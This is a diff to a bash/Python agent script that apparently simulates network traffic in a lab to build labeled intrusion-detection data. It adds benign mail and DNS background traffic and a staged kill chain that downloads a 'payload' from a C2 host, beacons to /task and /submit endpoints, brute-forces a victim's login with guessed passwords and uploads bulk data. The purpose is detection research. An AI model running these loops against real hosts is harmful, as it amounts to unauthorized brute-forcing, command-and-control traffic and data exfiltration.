@@ -61,6 +61,22 @@ PEER_PASSES="${PEER_PASSES:-0}"               # sweep repetitions, 0 = loop
 # Tool push (lateral movement T1570 / admin file transfer). >0 enables an
 # asymmetric upload to each peer alongside the connects. 0 = connect-only (recon).
 PEER_PUSH_BYTES="${PEER_PUSH_BYTES:-0}"
+# Mail server (full_chain world): every host polls it periodically ("checks
+# mail") for the whole capture — benign substrate the phishing click blends into.
+# "-" / 0 = disabled.
+MAIL_IP="${MAIL_IP:--}"
+MAIL_PORT="${MAIL_PORT:-143}"
+MAIL_POLL_INTERVAL_S="${MAIL_POLL_INTERVAL_S:-0}"
+# full_chain kill-chain stages, base64(JSON list), run in sequence in-window.
+# "-" / empty = not a chain host.
+STAGES_B64="${STAGES_B64:--}"
+# Internal DNS resolver (benign substrate): every host resolves names against it
+# periodically so the capture carries realistic DNS (proto=udp, service=dns).
+# "-" / 0 = disabled.
+DNS_RESOLVER_IP="${DNS_RESOLVER_IP:--}"
+DNS_PORT="${DNS_PORT:-53}"
+DNS_INTERVAL_S="${DNS_INTERVAL_S:-0}"
+DNS_DOMAINS="${DNS_DOMAINS:-www.example.com}"
 
 # ── Benign browsing (background, runs for the whole capture) ─────────────────────
 benign_browse() {
@@ -307,13 +323,239 @@ print(f"peer push sent {n} tools over {p} pass(es)", flush=True)
 PY
 }
 
+# -- Mail check (every host, whole capture) --------------------------------------
+# Periodic short connect to the mail server (IMAP-ish): the benign mail substrate
+# for the full_chain world. A phish lands here as ordinary mail, so this traffic
+# is never labeled attack; it is the near-miss the click has to be told apart from.
+mail_check() {
+    MAIL_IP="$MAIL_IP" MAIL_PORT="$MAIL_PORT" IV="$MAIL_POLL_INTERVAL_S" \
+    STOP="$STOP_FILE" TOTAL="$TOTAL_S" python3 - <<'PY'
+import os, time, socket, random
+ip=os.environ["MAIL_IP"]; port=int(os.environ["MAIL_PORT"])
+iv=float(os.environ["IV"]); stop=os.environ["STOP"]; total=float(os.environ["TOTAL"])
+end=time.time()+total; n=0
+while time.time()<end and not os.path.exists(stop):
+    s=socket.socket(socket.AF_INET, socket.SOCK_STREAM); s.settimeout(5)
+    try:
+        s.connect((ip, port))
+        try: s.recv(256)
+        except OSError: pass
+    except OSError: pass
+    finally: s.close()
+    n+=1
+    time.sleep(max(1.0, min(iv*(1+random.uniform(-0.3,0.3)), end-time.time())))
+print(f"mail check made {n} polls", flush=True)
+PY
+}
+
+# -- DNS lookups (every host, whole capture) -------------------------------------
+# Periodic real DNS A-queries to the internal resolver, so the sensor records
+# proto=udp, service=dns — the backbone protocol a router-based sensor sees in any
+# real network. Benign substrate; never labeled attack. Dependency-free: the DNS
+# query packet is hand-built (stdlib socket), matching dns_resolver.py.
+dns_lookups() {
+    DNS_IP="$DNS_RESOLVER_IP" DNS_PORT="$DNS_PORT" IV="$DNS_INTERVAL_S" \
+    DOMAINS="$DNS_DOMAINS" STOP="$STOP_FILE" TOTAL="$TOTAL_S" python3 - <<'PY'
+import os, time, socket, random, struct
+ip=os.environ["DNS_IP"]; port=int(os.environ["DNS_PORT"])
+iv=float(os.environ["IV"]); stop=os.environ["STOP"]; total=float(os.environ["TOTAL"])
+domains=[d for d in os.environ["DOMAINS"].split(",") if d]
+
+def query_packet(name):
+    txn=random.randint(0, 0xFFFF)
+    # id, flags(RD), qdcount=1, ancount, nscount, arcount  (6 fields)
+    header=struct.pack(">HHHHHH", txn, 0x0100, 1, 0, 0, 0)
+    q=b"".join(struct.pack("B", len(l))+l.encode() for l in name.split(".")) + b"\x00"
+    return header + q + struct.pack(">HH", 1, 1)            # QTYPE=A, QCLASS=IN
+
+end=time.time()+total; n=0
+while time.time()<end and not os.path.exists(stop):
+    name=random.choice(domains) if domains else "www.example.com"
+    s=socket.socket(socket.AF_INET, socket.SOCK_DGRAM); s.settimeout(3)
+    try:
+        s.sendto(query_packet(name), (ip, port))
+        try: s.recvfrom(4096)
+        except OSError: pass
+    except OSError: pass
+    finally: s.close()
+    n+=1
+    time.sleep(max(0.5, min(iv*(1+random.uniform(-0.3,0.3)), end-time.time())))
+print(f"dns made {n} lookups", flush=True)
+PY
+}
+
+# -- Payload download (full_chain stage 1: initial_access) -----------------------
+# The "click": fetch a payload from the attacker web host (endpoint:port) via
+# GET /download/<size>. A download is response-heavy (resp_bytes >> orig_bytes),
+# the inverse of an upload, and overlaps ordinary software/content downloads.
+download_payload() {
+    local port="$1" size="$2" count="$3" duration_s="$4"
+    C2_IP="$C2_IP" PORT="$port" SZ="$size" CNT="$count" DUR="$duration_s" \
+    STOP="$STOP_FILE" python3 - <<'PY'
+import os, time, random, urllib.request, urllib.error
+host=os.environ["C2_IP"]; port=os.environ["PORT"]; sz=int(os.environ["SZ"])
+cnt=max(1,int(os.environ["CNT"])); dur=float(os.environ["DUR"]); stop=os.environ["STOP"]
+base=f"http://{host}:{port}"
+gap=dur/cnt if cnt else dur; n=0
+for i in range(cnt):
+    if os.path.exists(stop): break
+    try:
+        urllib.request.urlopen(base+f"/download/{int(sz*random.uniform(0.8,1.2))}", timeout=120).read()
+        n+=1
+    except (urllib.error.URLError, OSError) as e:
+        print(f"download error: {e}", flush=True)
+    time.sleep(max(0.2, min(gap, dur)))
+print(f"downloaded {n} payload object(s)", flush=True)
+PY
+}
+
+# -- Credential brute-force (full_chain stage 4: credential_access) --------------
+# Many short connect/try/close sessions to ONE victim target's auth port (a
+# password-guessing loop, ATT&CK T1110). Per-flow it overlaps a user mistyping a
+# password; the tell is the host-level VOLUME + the single-target focus.
+cred_brute() {
+    local victim="$1" port="$2" attempts="$3" gap_ms="$4" duration_s="$5"
+    [[ "$victim" == "-" || -z "$victim" ]] && return 0
+    VIC="$victim" PORT="$port" ATT="$attempts" GAP="$gap_ms" DUR="$duration_s" \
+    STOP="$STOP_FILE" python3 - <<'PY'
+import os, time, socket, random
+ip=os.environ["VIC"]; port=int(os.environ["PORT"]); att=int(os.environ["ATT"])
+gap=float(os.environ["GAP"])/1000.0; dur=float(os.environ["DUR"]); stop=os.environ["STOP"]
+end=time.time()+dur; n=0
+for i in range(att):
+    if time.time()>=end or os.path.exists(stop): break
+    s=socket.socket(socket.AF_INET, socket.SOCK_STREAM); s.settimeout(3)
+    try:
+        s.connect((ip, port))
+        s.sendall(b"USER admin\r\nPASS guess%d\r\n" % i)   # small auth-sized try
+        try: s.recv(256)
+        except OSError: pass
+    except OSError: pass
+    finally: s.close()
+    n+=1
+    time.sleep(max(0.0, min(gap*(1+random.uniform(-0.3,0.3)), end-time.time())))
+print(f"cred brute made {n} attempts", flush=True)
+PY
+}
+
+# -- Arg-based HTTP beacon (full_chain stage 2) ----------------------------------
+# Same quiet plain-HTTP C2 as http_beacon, but parameterized so the chain runner
+# can invoke it for a bounded sub-window.
+beacon_run() {
+    local port="$1" ci="$2" cj="$3" pb="$4" rpc="$5" duration_s="$6"
+    C2_IP="$C2_IP" PORT="$port" CI="$ci" CJ="$cj" PB="$pb" RPC="$rpc" \
+    ATTACK_S="$duration_s" STOP="$STOP_FILE" python3 - <<'PY'
+import os, time, random, urllib.request, urllib.error
+host=os.environ["C2_IP"]; port=os.environ["PORT"]
+ci=float(os.environ["CI"]); cj=float(os.environ["CJ"])/100.0
+pb=int(os.environ["PB"]); rpc=int(os.environ["RPC"])
+attack=float(os.environ["ATTACK_S"]); stop=os.environ["STOP"]
+base=f"http://{host}:{port}"; end=time.time()+attack; n=0
+while time.time()<end and not os.path.exists(stop):
+    for _ in range(max(1, rpc)):
+        try:
+            urllib.request.urlopen(base+f"/task?id={random.randint(1,9999)}", timeout=10).read(); n+=1
+        except (urllib.error.URLError, OSError) as e:
+            print(f"beacon poll error: {e}", flush=True)
+        if random.random()<0.5:
+            data=b"x"*max(1, int(pb*random.uniform(0.5,1.0)))
+            try:
+                urllib.request.urlopen(urllib.request.Request(base+"/submit", data=data,
+                    headers={"Content-Type":"application/octet-stream"}, method="POST"), timeout=10).read(); n+=1
+            except (urllib.error.URLError, OSError) as e:
+                print(f"beacon post error: {e}", flush=True)
+    remaining=end-time.time()
+    if remaining<=0: break
+    time.sleep(max(0.0, min(ci*(1+random.uniform(-cj,cj)), remaining)))
+print(f"chain beacon made {n} requests", flush=True)
+PY
+}
+
+# -- Full kill chain (compromised, in-window) ------------------------------------
+# Decode the host's ordered stages (base64 JSON from the plan) into one line each
+# and run them SEQUENTIALLY: sleep the inter-stage gap, then run the stage for its
+# duration. Sequential, non-overlapping stages are what let the labeler assign one
+# host several attack classes purely by time window + destination.
+emit_stages() {
+    STAGES_B64="$STAGES_B64" python3 - <<'PY'
+import os, json, base64
+stages=json.loads(base64.b64decode(os.environ["STAGES_B64"]))
+for s in stages:
+    cls=s["class"]; rs=s["rel_start"]; re=s["rel_end"]
+    if cls=="initial_access":
+        f=[s.get("port",0), s.get("download_bytes",500000), s.get("download_count",1)]
+    elif cls=="command_and_control":
+        f=[s.get("port",0), s.get("check_in_interval_s",30), s.get("c2_jitter_pct",20),
+           s.get("payload_bytes",512), s.get("requests_per_checkin",3)]
+    elif cls=="reconnaissance":
+        f=[s.get("peer_targets","") or "-", s.get("peer_ports","") or "-",
+           s.get("peer_interval_ms",200), s.get("peer_passes",1)]
+    elif cls=="credential_access":
+        f=[s.get("victim","") or "-", s.get("cred_port",0), s.get("cred_attempts",50),
+           s.get("cred_gap_ms",300)]
+    elif cls=="lateral_movement":
+        f=[s.get("victim","") or "-", s.get("lateral_ports","") or "-",
+           s.get("tool_bytes",1000000), s.get("lateral_gap_ms",1000), s.get("lateral_passes",1)]
+    elif cls=="exfiltration":
+        f=[s.get("port",0), s.get("exfil_bulk_bytes",50000000), s.get("exfil_bulk_count",2)]
+    else:
+        f=[]
+    print(cls, rs, re, *f)
+PY
+}
+
+# Run stages ANCHORED to their planned offsets (rel_start/rel_end from the chain
+# start), not back-to-back: a stage that finishes early must NOT shift later
+# stages, or their flows would drift out of the labeler's per-stage window. We
+# sleep until chain_start+rel_start, then run the behavior bounded to the stage's
+# duration. chain_start ≈ T0+warmup (the labeler's anchor); the ±5s stage-window
+# margins absorb the small agent↔router clock skew.
+run_chain() {
+    local chain_start; chain_start="$(date +%s.%N)"
+    local cls rs re a b c d e dur wait
+    while read -r cls rs re a b c d e; do
+        wait="$(python3 -c "import time;print(max(0.0, ${chain_start}+${rs}-time.time()))")"
+        sleep "$wait"
+        [[ -e "$STOP_FILE" ]] && break
+        dur="$(python3 -c "print(max(1.0, ${re}-${rs}))")"
+        case "$cls" in
+            initial_access)      download_payload "$a" "$b" "$c" "$dur" ;;
+            command_and_control) beacon_run "$a" "$b" "$c" "$d" "$e" "$dur" ;;
+            reconnaissance)      peer_probe "$a" "$b" "$c" "$d" "$dur" ;;
+            credential_access)   cred_brute "$a" "$b" "$c" "$d" "$dur" ;;
+            lateral_movement)    peer_push "$a" "$b" "$c" "$d" "$e" "$dur" ;;
+            exfiltration)        upload_loop "$a" bulk 0 0 0 "$b" "$c" "$dur" ;;
+        esac
+    done < <(emit_stages)
+}
+
 benign_browse >>"${LOG_PREFIX}.benign.log" 2>&1 &
 bpid=$!
 
-# Benign twin for recon/lateral: monitoring/health checks (and, for lateral, an
-# admin host's file pushes) to a managed subset, whole capture, on benign hosts.
+# DNS lookups: every host, whole capture (gated on DNS_RESOLVER_IP).
+dpid=""
+if [[ "$DNS_RESOLVER_IP" != "-" && "$DNS_INTERVAL_S" != "0" ]]; then
+    dns_lookups >>"${LOG_PREFIX}.dns.log" 2>&1 &
+    dpid=$!
+fi
+
+# Mail check: every host, whole capture (full_chain world only — gated on MAIL_IP).
+mpid=""
+if [[ "$MAIL_IP" != "-" && "$MAIL_POLL_INTERVAL_S" != "0" ]]; then
+    mail_check >>"${LOG_PREFIX}.mail.log" 2>&1 &
+    mpid=$!
+fi
+
+# Benign peer cover: monitoring/health checks (and admin file pushes) to a managed
+# subset, whole capture. Runs for benign hosts AND for compromised hosts whose
+# attack is NOT peer-based (tunnel/exfil) — a compromised workstation still does its
+# normal peer activity as cover. For a peer-based attack (recon/lateral) the host's
+# peer channel is the attack itself, so the planner gives it no benign peer knobs
+# and this is skipped (belt-and-suspenders: the ATTACK_CLASS guard below).
 ppid=""; qpid=""
-if [[ "$ROLE" == "benign" && "$PEER_TARGETS" != "-" ]]; then
+if [[ "$PEER_TARGETS" != "-" ]] \
+   && { [[ "$ROLE" == "benign" ]] \
+        || { [[ "$ATTACK_CLASS" != "reconnaissance" ]] && [[ "$ATTACK_CLASS" != "lateral_movement" ]]; }; }; then
     peer_probe "$PEER_TARGETS" "$PEER_PORTS" "$PEER_INTERVAL_MS" "$PEER_PASSES" "$TOTAL_S" \
         >>"${LOG_PREFIX}.peer.log" 2>&1 &
     ppid=$!
@@ -338,6 +580,10 @@ if [[ "$ROLE" == "compromised" ]]; then
     sleep "$WARMUP_S"
     if [[ ! -e "$STOP_FILE" ]]; then
         case "$ATTACK_CLASS" in
+            full_chain)
+                # walk the whole kill chain in sequence, on top of benign cover
+                run_chain >>"${LOG_PREFIX}.chain.log" 2>&1
+                ;;
             reconnaissance)
                 # scan a broad subset of the far-segment pool, in a burst
                 peer_probe "$PEER_TARGETS" "$PEER_PORTS" "$PEER_INTERVAL_MS" \
@@ -371,6 +617,8 @@ if [[ "$ROLE" == "compromised" ]]; then
 fi
 
 wait "$bpid" 2>/dev/null || true
+[[ -n "$dpid" ]] && wait "$dpid" 2>/dev/null || true
+[[ -n "$mpid" ]] && wait "$mpid" 2>/dev/null || true
 [[ -n "$upid" ]] && wait "$upid" 2>/dev/null || true
 [[ -n "$ppid" ]] && wait "$ppid" 2>/dev/null || true
 [[ -n "$qpid" ]] && wait "$qpid" 2>/dev/null || true
